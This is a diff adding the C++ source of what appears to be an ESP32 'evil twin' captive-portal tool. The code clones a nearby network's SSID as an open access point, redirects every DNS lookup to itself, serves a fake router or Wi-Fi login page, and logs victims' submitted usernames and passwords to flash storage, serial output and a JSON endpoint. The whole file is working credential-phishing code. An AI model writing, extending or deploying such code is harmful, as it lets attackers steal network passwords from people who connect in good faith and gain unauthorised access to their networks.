@@ -1,0 +1,92 @@
+#include "portal.h"
+#include "config.h"
+#include "portal_pages.h"
+#include <WiFi.h>
+#include <DNSServer.h>
+#include <LittleFS.h>
+#include <ArduinoJson.h>
+
+static DNSServer s_dns;
+static bool      s_on = false;
+static const char* s_page = PORTAL_ROUTER;
+static const IPAddress s_ip(192, 168, 4, 1);
+
+void portalInit() {
+  if (!LittleFS.begin(true)) {         // true = format if mount fails
+    Serial.println("[portal] LittleFS mount failed");
+  }
+}
+
+bool portalStart(const String& ssid, const String& tmpl) {
+  if (ssid.length() == 0 || ssid.length() > 32) return false;
+  s_page = (tmpl == "wifi") ? PORTAL_WIFI : PORTAL_ROUTER;
+
+  // Reconfigure the AP as an OPEN network with the chosen (cloned) SSID.
+  WiFi.softAPdisconnect(false);
+  WiFi.softAPConfig(s_ip, s_ip, IPAddress(255, 255, 255, 0));
+  WiFi.softAP(ssid.c_str());                 // open, no password
+  delay(100);
+
+  s_dns.setErrorReplyCode(DNSReplyCode::NoError);
+  s_dns.start(53, "*", s_ip);                // hijack every domain
+  s_on = true;
+  Serial.printf("[portal] started as \"%s\" (open)\n", ssid.c_str());
+  return true;
+}
+
+void portalStop() {
+  if (!s_on) return;
+  s_dns.stop();
+  s_on = false;
+  // Restore the normal control AP
+  WiFi.softAPdisconnect(false);
+  WiFi.softAPConfig(s_ip, s_ip, IPAddress(255, 255, 255, 0));
+  if (strlen(AP_PASS_DEFAULT) >= 8) WiFi.softAP(AP_SSID_DEFAULT, AP_PASS_DEFAULT, AP_CHANNEL);
+  else                              WiFi.softAP(AP_SSID_DEFAULT);
+  Serial.println("[portal] stopped, control AP restored");
+}
+
+bool portalRunning()        { return s_on; }
+void portalTick()           { if (s_on) s_dns.processNextRequest(); }
+const char* portalPageHtml(){ return s_page; }
+const char* portalDoneHtml(){ return PORTAL_DONE; }
+
+void portalCapture(const String& ip, const String& user,
+                   const String& pass, const String& ua) {
+  File f = LittleFS.open(CREDS_FILE, FILE_APPEND);
+  if (!f) return;
+  // tab-separated: epoch_ms, ip, user, pass, user-agent
+  f.printf("%lu\t%s\t%s\t%s\t%s\n", (unsigned long)millis(),
+           ip.c_str(), user.c_str(), pass.c_str(), ua.c_str());
+  f.close();
+  Serial.printf("[portal] captured: %s / %s\n", user.c_str(), pass.c_str());
+}
+
+String portalCredsJson() {
+  JsonDocument doc;
+  JsonArray arr = doc["creds"].to<JsonArray>();
+  int count = 0;
+  File f = LittleFS.open(CREDS_FILE, FILE_READ);
+  if (f) {
+    while (f.available()) {
+      String line = f.readStringUntil('\n');
+      if (line.length() == 0) continue;
+      count++;
+      int t1 = line.indexOf('\t');
+      int t2 = line.indexOf('\t', t1 + 1);
+      int t3 = line.indexOf('\t', t2 + 1);
+      int t4 = line.indexOf('\t', t3 + 1);
+      if (t1 < 0 || t2 < 0 || t3 < 0) continue;
+      JsonObject o = arr.add<JsonObject>();
+      o["t"]    = line.substring(0, t1);
+      o["ip"]   = line.substring(t1 + 1, t2);
+      o["user"] = line.substring(t2 + 1, t3);
+      o["pass"] = line.substring(t3 + 1, t4 < 0 ? line.length() : t4);
+    }
+    f.close();
+  }
+  doc["count"] = count;
+  String out; serializeJson(doc, out); return out;
+}
+
+void portalClearCreds() { LittleFS.remove(CREDS_FILE); }
